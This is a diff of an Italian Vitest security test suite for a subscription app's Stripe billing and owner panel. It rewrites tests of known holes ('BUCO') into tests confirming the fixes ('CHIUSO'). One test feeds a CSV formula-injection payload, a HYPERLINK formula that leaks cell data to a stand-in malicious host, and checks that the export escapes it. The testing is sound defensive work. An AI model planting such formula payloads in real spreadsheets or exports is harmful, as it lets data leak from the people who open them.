@@ -1,4 +1,5 @@
 // (31/12) COLLAUDO OSTILE di pagamenti e pannello. Stripe è finto (env.STRIPE_FETCH), il database è finto, niente rete.
+// (31/12 sera) I buchi corretti hanno il nome 'CHIUSO:' e ora provano che il buco NON c'è più.
 // Ogni test PASSA descrivendo come si comporta il server OGGI. Dove c'è scritto "// BUCO:" il comportamento di oggi è sbagliato:
 // quando lo si corregge, quel test va girato al contrario.
 import { describe, it, expect, beforeEach } from 'vitest';
@@ -31,9 +32,11 @@ const abb = (campi = {}) => ({ id: 'sub_1', status: 'active', cancel_at_period_e
 const annuale = (campi = {}) => abb({ current_period_end: Math.floor(tra(365) / 1000), items: { data: [{ price: { recurring: { interval: 'year' } } }] }, ...campi });
 const pagato = (id = 'in_1', cliente = 'cus_1', centesimi = 1000) => avviso('invoice.paid', { id, customer: cliente, amount_paid: centesimi });
 const diStripe = f => chiamate.filter(f);
+let pagine, chiavi;
+const chiusi = () => diStripe(c => c.metodo === 'DELETE').map(c => c.strada).sort();
 
 beforeEach(() => {
-  _rifaiTabelle(); mandate = []; chiamate = []; abbonamenti = []; rotto = false; clienti = 0; giaChiuso = false;
+  _rifaiTabelle(); mandate = []; chiamate = []; abbonamenti = []; rotto = false; clienti = 0; giaChiuso = false; pagine = []; chiavi = {};
   env = { DB: fintoD1(), SALE: 'sale-di-prova', PASSWORD_PANNELLO: PW, MANDA_EMAIL: async (email, codice) => { mandate.push({ email, codice }); },
     STRIPE_CHIAVE: 'sk_test_finta', STRIPE_FIRMA: FIRMA, STRIPE_PREZZO_MESE: 'price_mese', STRIPE_PREZZO_ANNO: 'price_anno',
     STRIPE_FETCH: async (url, opz) => {
@@ -41,10 +44,13 @@ beforeEach(() => {
       chiamate.push({ metodo: opz.method, strada, campi });
       const ok = d => new Response(JSON.stringify(d), { status: 200 });
       if (rotto) return new Response(JSON.stringify({ error: { message: 'giù' } }), { status: 500 });
-      if (strada === 'customers') { await new Promise(r => setTimeout(r, 5)); return ok({ id: 'cus_' + (++clienti) }); }
-      if (strada === 'checkout/sessions') return ok({ id: 'cs_' + chiamate.length, url: 'https://checkout.stripe.com/paga/cs_' + chiamate.length });
+      if (strada === 'customers') { const k = opz.headers['Idempotency-Key']; if (k && chiavi[k]) return ok({ id: chiavi[k] }); const id = 'cus_' + (++clienti); if (k) chiavi[k] = id; await new Promise(r => setTimeout(r, 5)); return ok({ id }); }
+      if (strada === 'checkout/sessions') { const id = 'cs_' + chiamate.length; pagine.push(id); return ok({ id, url: 'https://checkout.stripe.com/paga/' + id }); }
+      if (strada.startsWith('checkout/sessions?')) return ok({ data: pagine.map(id => ({ id })) });
+      if (/^checkout\/sessions\/.+\/expire$/.test(strada)) { pagine = pagine.filter(id => id !== strada.split('/')[2]); return ok({}); }
+      if (strada.startsWith('charges/')) return ok({ id: strada.split('/')[1], customer: 'cus_1' });
       if (strada === 'billing_portal/sessions') return ok({ url: 'https://billing.stripe.com/p/1' });
-      if (strada.startsWith('subscriptions?')) return ok({ data: abbonamenti });   // (il finto non filtra per cliente: in ogni test c'è un cliente solo che conta)
+      if (strada.startsWith('subscriptions?')) { const di = new URLSearchParams(strada.split('?')[1]).get('customer'); return ok({ data: abbonamenti.filter(s => !s.customer || s.customer === di) }); }   // (il finto non filtra per cliente: in ogni test c'è un cliente solo che conta)
       if (strada.startsWith('subscriptions/') && opz.method === 'DELETE' && giaChiuso) return new Response(JSON.stringify({ error: { message: 'No such subscription' } }), { status: 404 });
       if (strada.startsWith('subscriptions/')) return ok({ id: strada.split('/')[1] });
       return new Response('{}', { status: 404 });
@@ -126,7 +132,7 @@ describe('1. Avvisi di Stripe: firma, doppioni, ordine, account degli altri', ()
   // BUCO (ALTA, se sull'account Stripe sono accesi metodi "lenti" come l'addebito SEPA, o in caso di contestazione/rimborso):
   // l'abbonamento parte "active" e il server dà subito Pro fino a fine periodo (un ANNO con l'annuale). Se poi il pagamento torna
   // indietro, Stripe lo mette "past_due"/"unpaid": il server "non allunga", ma la scadenza lunga è già scritta e NON la riaccorcia.
-  it('BUCO: annuale attivo → il pagamento torna indietro (past_due / unpaid) → resta Pro per tutto l’anno', async () => {
+  it('CHIUSO: annuale attivo → il pagamento torna indietro (past_due / unpaid) → Pro solo per altri 3 giorni; se poi incassa torna l’anno', async () => {
     const g = await entra(); await chiedi('/account/paga', { ogni: 'anno' }, g);
     abbonamenti = [annuale()]; await pagato('in_1', 'cus_1', 9900);
     expect(utente().pro_fino).toBe(giorno(tra(366)));
@@ -134,20 +140,35 @@ describe('1. Avvisi di Stripe: firma, doppioni, ordine, account degli altri', ()
       abbonamenti = [annuale({ status })];
       await avviso('invoice.payment_failed', { id: 'in_1', customer: 'cus_1' });
       await avviso('customer.subscription.updated', { id: 'sub_1', customer: 'cus_1' });
-      expect(pianoDi(utente(), oggi())).toMatchObject({ tipo: 'pro', fino: giorno(tra(366)) });   // dovrebbe NON essere più Pro
+      expect(utente().pro_fino).toBe(giorno(tra(3)));
     }
+    expect(righe("SELECT * FROM storia WHERE dettaglio LIKE 'Pagamento tornato indietro%'").length).toBe(1);
+    abbonamenti = [annuale()]; await avviso('customer.subscription.updated', { id: 'sub_1', customer: 'cus_1' });
+    expect(utente().pro_fino).toBe(giorno(tra(366)));
   });
   // BUCO (MEDIA): rimborso e contestazione (chargeback) non sono tra gli avvisi ascoltati. Se il titolare rimborsa da Stripe senza
   // anche annullare l'abbonamento, o la banca del cliente si riprende i soldi, sul server non cambia niente.
-  it('BUCO: rimborso e contestazione vengono ignorati: resta Pro e il pagamento resta segnato come incassato', async () => {
+  it('CHIUSO: rimborso intero senza abbonamento attivo, o contestazione → Pro tolto subito e scritto nella Storia', async () => {
     await pro();
-    for (const tipo of ['charge.refunded', 'charge.dispute.created', 'charge.dispute.funds_withdrawn', 'refund.created', 'invoice.voided', 'invoice.marked_uncollectible']) {
-      const r = await avviso(tipo, { id: 'x_1', customer: 'cus_1', amount_refunded: 1000 });
-      expect((await r.json()).ignorato).toBe(tipo);
-    }
+    // rimborso con l'abbonamento ancora attivo (per esempio un doppione rimborsato): resta Pro, ma resta scritto
+    await avviso('charge.refunded', { id: 'ch_1', customer: 'cus_1', refunded: true });
     expect(pianoDi(utente(), oggi()).tipo).toBe('pro');
-    expect(righe('SELECT importo FROM pagamenti_abb')).toEqual([{ importo: 10 }]);
-    expect(chiamate.length).toBe(0);
+    // rimborso parziale: non cambia niente
+    await avviso('charge.refunded', { id: 'ch_1', customer: 'cus_1', refunded: false, amount_refunded: 100 });
+    expect(pianoDi(utente(), oggi()).tipo).toBe('pro');
+    // contestazione: si chiude l'abbonamento e il Pro va via subito
+    chiamate.length = 0;
+    await avviso('charge.dispute.created', { id: 'dp_1', charge: 'ch_1' });
+    expect(chiusi()).toEqual(['subscriptions/sub_1']);
+    expect(pianoDi(utente(), oggi()).tipo).not.toBe('pro');
+    expect(righe("SELECT * FROM storia WHERE dettaglio LIKE 'CONTESTAZIONE%'").length).toBe(1);
+  });
+  it('CHIUSO: rimborso intero dopo aver annullato l’abbonamento → Pro tolto subito', async () => {
+    await pro();
+    abbonamenti = [abb({ status: 'canceled', ended_at: Math.floor(Date.now() / 1000) })];
+    await avviso('charge.refunded', { id: 'ch_1', customer: 'cus_1', refunded: true });
+    expect(pianoDi(utente(), oggi()).tipo).not.toBe('pro');
+    expect(righe("SELECT * FROM storia WHERE dettaglio = 'Rimborso su Stripe: Pro tolto'").length).toBe(1);
   });
   // BUCO (BASSA): il server non guarda QUALE prezzo ha l'abbonamento attivo, né quanto è stato pagato. Qualunque abbonamento "active"
   // del cliente vale Pro (per esempio uno da 1 € creato a mano su Stripe, o un cambio tariffa dal portale se un giorno viene acceso).
@@ -174,7 +195,7 @@ describe('2. Le strade dell’app: pagare, disdire, eliminare', () => {
     expect((await chiedi('/account/paga', {}, 'gettone-inventato')).status).toBe(401);
   });
   it('a posto: il corpo della richiesta non può scegliere prezzo, cliente o abbonamento (di un altro)', async () => {
-    const gA = await pro('anna@esempio.it');
+    const gA = await pro('anna@esempio.it'); abbonamenti = [abb({ customer: 'cus_1' })];
     const gB = await entra('furbo@esempio.it', 'tel-2');
     await chiedi('/account/paga', { ogni: 'mese', customer: 'cus_1', stripe_cliente: 'cus_1', price: 'price_gratis', client_reference_id: 'x' }, gB);
     const pagina = chiamate.filter(c => c.strada === 'checkout/sessions').at(-1).campi;
@@ -203,91 +224,90 @@ describe('2. Le strade dell’app: pagare, disdire, eliminare', () => {
   // tutte e due valide (su Stripe restano aperte 24 ore): la prima non viene chiusa. Il 409 "già Pro" scatta solo dopo il primo
   // pagamento e solo per le pagine NUOVE. Se le paga tutte e due (due schede, o torna indietro e riprova) ha due abbonamenti attivi.
   // Il server ne ricorda UNO solo: disdetta ed Elimina account fermano quello, l'altro continua ad addebitare.
-  it('BUCO: due pagine di pagamento aperte → due abbonamenti → disdetta ed Elimina ne fermano uno solo', async () => {
+  it('CHIUSO: una pagina di pagamento per volta; se nascono lo stesso due abbonamenti il secondo si chiude; disdetta ed Elimina li prendono tutti', async () => {
     const g = await entra();
     expect((await chiedi('/account/paga', {}, g)).status).toBe(200);
     expect((await chiedi('/account/paga', {}, g)).status).toBe(200);
-    expect(diStripe(c => c.strada === 'checkout/sessions').length).toBe(2);
-    expect(diStripe(c => /expire/.test(c.strada)).length).toBe(0);            // la prima pagina non viene fatta scadere
-    abbonamenti = [abb({ id: 'sub_2' }), abb({ id: 'sub_1' })];               // le ha pagate tutte e due
-    await pagato('in_1'); await pagato('in_2');
-    expect(righe('SELECT * FROM pagamenti_abb').length).toBe(2);              // due addebiti segnati…
-    expect(utente().stripe_abbonamento).toBe('sub_2');                        // …ma un abbonamento solo ricordato
+    expect(diStripe(c => /expire/.test(c.strada)).length).toBe(1);            // la prima pagina è stata fatta scadere
+    expect(pagine.length).toBe(1);
+    // caso limite: le ha pagate tutte e due lo stesso (due telefoni nello stesso istante)
+    abbonamenti = [abb({ id: 'sub_2', created: 20 }), abb({ id: 'sub_1', created: 10 })];
+    chiamate.length = 0;
+    await pagato('in_1');
+    expect(chiusi()).toEqual(['subscriptions/sub_2']);                        // il doppione è chiuso, resta il primo
+    expect(utente().stripe_abbonamento).toBe('sub_1');
+    expect(righe("SELECT * FROM storia WHERE dettaglio LIKE 'DOPPIO abbonamento%'").length).toBe(1);
+    // e se il doppione fosse ancora vivo, disdetta ed Elimina li prendono tutti e due
     chiamate.length = 0;
     await chiedi('/account/disdici', {}, g);
-    expect(diStripe(c => c.metodo === 'POST' && c.strada.startsWith('subscriptions/')).map(c => c.strada)).toEqual(['subscriptions/sub_2']);
+    expect(diStripe(c => c.metodo === 'POST' && c.strada.startsWith('subscriptions/')).map(c => c.strada).sort()).toEqual(['subscriptions/sub_1', 'subscriptions/sub_2']);
+    chiamate.length = 0;
     expect((await chiedi('/account/elimina', {}, g)).status).toBe(200);
-    expect(diStripe(c => c.metodo === 'DELETE').map(c => c.strada)).toEqual(['subscriptions/sub_2']);   // sub_1 resta vivo su Stripe, senza account
+    expect(chiusi()).toEqual(['subscriptions/sub_1', 'subscriptions/sub_2']);
     expect(utente()).toBeFalsy();
   });
   // BUCO (MEDIA: paga e non diventa Pro): due tocchi insieme su "Passa a Pro" al primo acquisto creano DUE clienti su Stripe.
   // Sul server resta scritto l'ultimo; se la persona paga sulla pagina dell'altro, l'avviso arriva per un "cliente sconosciuto".
-  it('BUCO: due richieste di pagamento nello stesso momento creano due clienti Stripe: uno resta orfano', async () => {
+  it('CHIUSO: due richieste di pagamento nello stesso momento → un cliente Stripe solo', async () => {
     const g = await entra();
     const [a, b] = await Promise.all([chiedi('/account/paga', {}, g), chiedi('/account/paga', {}, g)]);
     expect([a.status, b.status]).toEqual([200, 200]);
-    expect(diStripe(c => c.strada === 'customers').length).toBe(2);
-    const scritto = utente().stripe_cliente, orfano = scritto === 'cus_1' ? 'cus_2' : 'cus_1';
-    expect(diStripe(c => c.strada === 'checkout/sessions').map(c => c.campi.customer).sort()).toEqual(['cus_1', 'cus_2']);
-    abbonamenti = [abb()];
-    expect((await (await pagato('in_1', orfano)).json()).ignorato).toBe('cliente sconosciuto');   // ha pagato, ma non diventa Pro
-    expect(utente().piano).not.toBe('pro');
+    expect(diStripe(c => c.strada === 'checkout/sessions').map(c => c.campi.customer)).toEqual(['cus_1', 'cus_1']);
+    expect(utente().stripe_cliente).toBe('cus_1');
+    abbonamenti = [abb()]; await pagato('in_1', 'cus_1');
+    expect(utente().piano).toBe('pro');
   });
   // BUCO (ALTA: due addebiti): rinnovo non passato (past_due, Stripe riprova da solo per giorni). Per l'app la persona non è più Pro
   // e vede "Passa a Pro": /account/paga le apre una pagina NUOVA senza chiudere l'abbonamento vecchio. Se poi il vecchio addebito
   // passa (ha rimesso soldi sulla carta), paga due volte.
-  it('BUCO: con un rinnovo in ritardo (past_due) si apre un secondo abbonamento; il vecchio resta lì a riprovare', async () => {
+  it('CHIUSO: con un rinnovo in ritardo (past_due) NON si apre un secondo abbonamento: si va a sistemare la carta', async () => {
     const g = await pro();
     sql('UPDATE utenti SET pro_fino = ?', giorno(tra(-2)));
     abbonamenti = [abb({ status: 'past_due' })];
-    const r = await chiedi('/account/paga', {}, g);
-    expect(r.status).toBe(200);
-    expect(diStripe(c => c.strada === 'checkout/sessions').length).toBe(1);
-    expect(diStripe(c => c.metodo === 'DELETE' || (c.metodo === 'POST' && c.strada.startsWith('subscriptions/'))).length).toBe(0);
-    // paga la pagina nuova: adesso ci sono sub_2 attivo e sub_1 che riprova. Il server dimentica sub_1.
-    abbonamenti = [abb({ id: 'sub_2' }), abb({ status: 'past_due' })];
-    await pagato('in_2');
-    expect(utente().stripe_abbonamento).toBe('sub_2');
+    const r = await chiedi('/account/paga', {}, g), d = await r.json();
+    expect(r.status).toBe(200); expect(d).toMatchObject({ ritardo: true, url: 'https://billing.stripe.com/p/1' });
+    expect(diStripe(c => c.strada === 'checkout/sessions').length).toBe(0);
   });
   // BUCO (MEDIA): nello stesso stato (rinnovo in ritardo, Pro scaduto) la persona NON può disdire dall'app: "Non c'è un abbonamento
   // da disdire". Intanto Stripe continua a provare l'addebito. Le resta solo "Carta e ricevute" (se il portale è acceso) o Elimina account.
-  it('BUCO: con un rinnovo in ritardo l’app risponde "niente da disdire" e a Stripe non dice niente', async () => {
+  it('CHIUSO: con un rinnovo in ritardo "disdici" chiude l’abbonamento che sta riprovando', async () => {
     const g = await pro();
     sql('UPDATE utenti SET pro_fino = ?', giorno(tra(-2)));
     abbonamenti = [abb({ status: 'past_due' })];
     await avviso('invoice.payment_failed', { id: 'in_2', customer: 'cus_1' });
-    expect(utente().stripe_abbonamento).toBe('sub_1');
     chiamate.length = 0;
-    const r = await chiedi('/account/disdici', {}, g);
-    expect(r.status).toBe(400); expect((await r.json()).motivo).toBe('niente_da_disdire');
-    expect(chiamate.length).toBe(0);
+    expect((await chiedi('/account/disdici', {}, g)).status).toBe(200);
+    expect(chiusi()).toEqual(['subscriptions/sub_1']);
+    expect(utente().stripe_abbonamento).toBeNull();
   });
   // BUCO (ALTA: l'account sparisce, l'abbonamento continua ad addebitare): Elimina account chiude SOLO l'abbonamento che il server
   // ha già scritto (stripe_abbonamento). Se ha pagato ma l'avviso non è ancora arrivato (o si è perso), il server non chiede a Stripe
   // "c'è qualcosa di attivo?" e toglie l'account. Dopo, ogni avviso è di un "cliente sconosciuto": nessuno lo ferma più.
-  it('BUCO: Elimina account senza aver ancora ricevuto l’avviso → account tolto, abbonamento vivo, avvisi ignorati', async () => {
+  it('CHIUSO: Elimina account senza aver ancora ricevuto l’avviso → l’abbonamento si chiude lo stesso', async () => {
     const g = await entra(); await chiedi('/account/paga', {}, g);
     abbonamenti = [abb()];                                   // su Stripe ha pagato; l'avviso non è ancora arrivato
     chiamate.length = 0;
     expect((await chiedi('/account/elimina', {}, g)).status).toBe(200);
-    expect(chiamate.length).toBe(0);                         // a Stripe non è stato chiesto né detto niente
+    expect(chiusi()).toEqual(['subscriptions/sub_1']);
     expect(utente()).toBeFalsy();
-    expect((await (await pagato()).json()).ignorato).toBe('cliente sconosciuto');
-    expect((await (await avviso('invoice.paid', { id: 'in_rinnovo', customer: 'cus_1', amount_paid: 1000 })).json()).ignorato).toBe('cliente sconosciuto');
   });
   // (stessa radice) una pagina di pagamento aperta e non pagata resta valida dopo Elimina account: se la paga dopo, stesso risultato.
-  it('BUCO: Elimina account non fa scadere la pagina di pagamento aperta e non toglie il cliente su Stripe', async () => {
+  it('CHIUSO: Elimina account fa scadere la pagina di pagamento rimasta aperta', async () => {
     const g = await entra(); await chiedi('/account/paga', {}, g); chiamate.length = 0;
+    expect(pagine.length).toBe(1);
     await chiedi('/account/elimina', {}, g);
-    expect(chiamate.length).toBe(0);
+    expect(pagine.length).toBe(0);
   });
   // BUCO (MEDIA: la persona non riesce più a eliminare l'account): se l'abbonamento scritto sul server su Stripe è già chiuso
   // (avviso di chiusura perso, oppure la prima richiesta di chiusura è andata a buon fine ma la risposta si è persa per un timeout),
   // Stripe risponde errore a ogni tentativo e l'app dice per sempre "riprova tra poco".
-  it('BUCO: Elimina account resta bloccato per sempre se Stripe dice che quell’abbonamento non c’è più', async () => {
-    const g = await pro(); giaChiuso = true;
-    for (let i = 0; i < 3; i++) expect((await chiedi('/account/elimina', {}, g)).status).toBe(502);
+  it('CHIUSO: Elimina account passa anche se Stripe dice che quell’abbonamento non c’è più; se Stripe è giù, non elimina', async () => {
+    const g = await pro(); rotto = true;
+    expect((await chiedi('/account/elimina', {}, g)).status).toBe(502);
     expect(utente()).toBeTruthy();
+    rotto = false; giaChiuso = true;
+    expect((await chiedi('/account/elimina', {}, g)).status).toBe(200);
+    expect(utente()).toBeFalsy();
   });
   it('a posto: Elimina + rientro non regala giorni: stessa fine della prova, stesso Pro già pagato (non di più)', async () => {
     const g = await pro(); const prima = utente();
@@ -299,30 +319,29 @@ describe('2. Le strade dell’app: pagare, disdire, eliminare', () => {
   // BUCO (MEDIA: paga e perde mesi già pagati): chi ha un Pro segnato a mano dal pannello (per esempio 12 mesi) può comunque
   // aprire la pagina di pagamento (il 409 guarda solo gli abbonamenti Stripe). Appena paga, la scadenza diventa quella di Stripe:
   // i mesi già pagati a mano spariscono. Vale anche per chi è Pro "senza scadenza": alla fine dell'abbonamento Stripe il Pro finisce.
-  it('BUCO: Pro a mano per 12 mesi + abbonamento mensile Stripe → la scadenza scende a un mese', async () => {
+  it('CHIUSO: Pro a mano per 12 mesi → non può pagare un’altra volta; e se arriva lo stesso un abbonamento, la scadenza non scende', async () => {
     const g = await entra();
     const fino = (await (await pannello('pagamento', { utente: utente().id, importo: 99, mesi: 12 })).json()).fino;
+    expect((await chiedi('/account/paga', {}, g)).status).toBe(409);
+    sql("UPDATE utenti SET stripe_cliente = 'cus_1'"); abbonamenti = [abb()]; await pagato();
     expect(utente().pro_fino).toBe(fino);
-    expect((await chiedi('/account/paga', {}, g)).status).toBe(200);          // nessun "sei già in Pro"
-    abbonamenti = [abb()]; await pagato();
-    expect(utente().pro_fino).toBe(giorno(tra(31)));
-    expect(utente().pro_fino < fino).toBe(true);
   });
-  it('BUCO: Pro "senza scadenza" dato dal pannello + abbonamento Stripe che finisce → il Pro senza scadenza è perso', async () => {
+  it('CHIUSO: Pro "senza scadenza" dato dal pannello → resta senza scadenza anche se un abbonamento Stripe arriva e poi finisce', async () => {
     const g = await entra();
     await pannello('utente', { id: utente().id, piano: 'pro', pro_fino: '' });
+    expect((await chiedi('/account/paga', {}, g)).status).toBe(409);
+    sql("UPDATE utenti SET stripe_cliente = 'cus_1'"); abbonamenti = [abb()]; await pagato();
     expect(pianoDi(utente(), oggi())).toMatchObject({ tipo: 'pro', fino: null });
-    await chiedi('/account/paga', {}, g); abbonamenti = [abb()]; await pagato();
     abbonamenti = [abb({ status: 'canceled', ended_at: Math.floor(Date.now() / 1000) - 3 * 86400 })];
     await avviso('customer.subscription.deleted', { id: 'sub_1', customer: 'cus_1' });
-    expect(pianoDi(utente(), oggi()).tipo).not.toBe('pro');
+    expect(pianoDi(utente(), oggi())).toMatchObject({ tipo: 'pro', fino: null });
   });
   // BUCO (BASSA): senza limite. Ogni chiamata crea una pagina su Stripe e una riga nella Storia della persona.
-  it('BUCO: /account/paga si può chiamare a raffica: 30 pagine di pagamento e 30 righe di Storia', async () => {
+  it('CHIUSO: /account/paga a raffica → dopo 10 in un’ora il server dice basta, e resta aperta una pagina sola', async () => {
     const g = await entra();
-    for (let i = 0; i < 30; i++) expect((await chiedi('/account/paga', {}, g)).status).toBe(200);
-    expect(diStripe(c => c.strada === 'checkout/sessions').length).toBe(30);
-    expect(righe("SELECT * FROM storia WHERE cosa = 'pagamento'").length).toBe(30);
+    for (let i = 0; i < 10; i++) expect((await chiedi('/account/paga', {}, g)).status).toBe(200);
+    expect((await chiedi('/account/paga', {}, g)).status).toBe(429);
+    expect(pagine.length).toBe(1);
   });
 });
 
@@ -374,42 +393,44 @@ describe('3. Il pannello del titolare', () => {
 
   // BUCO (ALTA: addebiti a un cliente senza account): "Elimina account e dati online" dal pannello NON chiude l'abbonamento su Stripe
   // (lo fa solo l'Elimina dell'app). L'account sparisce, Stripe continua ad addebitare, gli avvisi diventano "cliente sconosciuto".
-  it('BUCO: Elimina dal pannello non dice niente a Stripe', async () => {
+  it('CHIUSO: Elimina dal pannello chiude prima l’abbonamento su Stripe; se Stripe è giù, non elimina', async () => {
     await pro(); const id = utente().id;
+    rotto = true; expect((await pannello('elimina', { id })).status).toBe(502); expect(utente()).toBeTruthy(); rotto = false;
     expect((await pannello('elimina', { id })).status).toBe(200);
     expect(utente()).toBeFalsy();
-    expect(chiamate.length).toBe(0);
-    expect((await (await avviso('invoice.paid', { id: 'in_2', customer: 'cus_1', amount_paid: 1000 })).json()).ignorato).toBe('cliente sconosciuto');
+    expect(chiusi()).toEqual(['subscriptions/sub_1']);
   });
   // BUCO (MEDIA): "Togli" su un pagamento arrivato da Stripe riporta la persona in PROVA (i pagamenti Stripe non ricordano "com'era prima"),
   // ma su Stripe l'abbonamento resta attivo e non parte nessun rimborso: paga e non ha Pro, finché non arriva un altro avviso.
-  it('BUCO: Togli un pagamento Stripe dal pannello → non è più Pro, ma l’abbonamento continua', async () => {
+  it('CHIUSO: Togli un pagamento Stripe dal pannello → sparisce dall’elenco, il piano non cambia', async () => {
     await pro(); const p = riga('SELECT * FROM pagamenti_abb');
     expect(p.fonte).toBe('stripe');
     const r = await (await pannello('togli-pagamento', { id: p.id })).json();
-    expect(r).toMatchObject({ cambiata: true, piano: 'prova' });
-    expect(utente()).toMatchObject({ piano: 'prova', stripe_abbonamento: 'sub_1' });
-    expect(chiamate.length).toBe(0);
+    expect(r).toMatchObject({ cambiata: false });
+    expect(utente()).toMatchObject({ piano: 'pro', stripe_abbonamento: 'sub_1' });
+    expect(righe('SELECT * FROM pagamenti_abb').length).toBe(0);
   });
   // BUCO (MEDIA): Bloccare, o rimettere "Prova", chi paga con Stripe non ferma gli addebiti. "Prova" dura fino al prossimo avviso, che rimette Pro.
-  it('BUCO: bloccare o mettere in Prova dal pannello chi paga con Stripe: Stripe non lo sa e continua', async () => {
-    const g = await pro(); const id = utente().id;
-    await pannello('utente', { id, stato: 'bloccato' });
-    await pannello('utente', { id, piano: 'prova' });
-    expect(chiamate.length).toBe(0);
-    await pannello('utente', { id, stato: 'attivo' });
-    await avviso('customer.subscription.updated', { id: 'sub_1', customer: 'cus_1' });
-    expect(utente().piano).toBe('pro');   // il "Prova" messo a mano è già sparito
-    expect(g).toBeTruthy();
+  it('CHIUSO: bloccare o mettere in Prova dal pannello chi paga con Stripe chiude il suo abbonamento', async () => {
+    await pro(); const id = utente().id;
+    expect((await pannello('utente', { id, stato: 'bloccato' })).status).toBe(200);
+    expect(chiusi()).toEqual(['subscriptions/sub_1']);
+    expect(utente().stripe_abbonamento).toBeNull();
+    const g2 = await pro('due@esempio.it'); chiamate.length = 0;
+    await pannello('utente', { id: utente('due@esempio.it').id, piano: 'prova' });
+    expect(chiusi().length).toBe(1);
+    expect(utente('due@esempio.it')).toMatchObject({ piano: 'prova', stripe_abbonamento: null });
+    expect(g2).toBeTruthy();
   });
   // BUCO (BASSA/MEDIA): il file "Scarica CSV" contiene i testi degli utenti così come sono. Un nome attività che comincia con = + - @
   // viene eseguito come FORMULA quando il titolare apre il file con Excel (può mandare fuori i dati del foglio o aprire un link).
-  it('BUCO: nel CSV un’attività che comincia con "=" resta una formula', async () => {
+  it('CHIUSO: nel CSV un’attività che comincia con "=" non è più una formula', async () => {
     const g = await entra();
     await chiedi('/account/profilo', { attivita: '=HYPERLINK("http://cattivo.esempio/?"&A2;"Clicca")', citta: '@SUM(1+1)', telefono: '+39 333' }, g);
     const csv = await (await pannello('csv')).text();
-    expect(csv).toContain('"=HYPERLINK(""http://cattivo.esempio/?""&A2;""Clicca"")"');
-    expect(csv).toContain('"@SUM(1+1)"');
+    expect(csv).toContain('"\'=HYPERLINK(""http://cattivo.esempio/?""&A2;""Clicca"")"');
+    expect(csv).toContain('"\'@SUM(1+1)"');
+    expect(csv).toContain('"+39 333"');   // un numero di telefono resta com'è
   });
   // BUCO (BASSA): il commento dice "10 password sbagliate in un'ora", ma chi tira a indovinare manda UNA richiesta per password:
   // ne prova 40 l'ora per indirizzo di rete (e cambiando indirizzo ricomincia: non c'è un tetto generale). TENTATIVI_ORA qui non conta.
